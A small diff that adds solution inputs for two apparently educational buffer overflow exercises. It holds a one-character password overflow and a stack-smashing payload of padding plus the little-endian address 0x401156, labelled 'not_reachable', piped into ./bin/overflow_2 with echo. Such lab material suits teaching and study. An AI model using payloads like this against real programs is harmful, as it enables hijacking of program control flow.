@@ -1,0 +1,9 @@
+overflow_1:
+password1
+// (8 characters + '1')
+
+overflow_2:
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaabbbbbbbbbbbbbbbbcccccccc\x56\x11\x40\x00\x00\x00\x00\x00\x00
+// (32 'a' + 16 'b' + 8 'c' + not_reachable address (0x401156) in little endian)
+
+echo -ne "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaabbbbbbbbbbbbbbbbcccccccc\x56\x11\x40\x00\x00\x00\x00\x00\x00" | ./bin/overflow_2
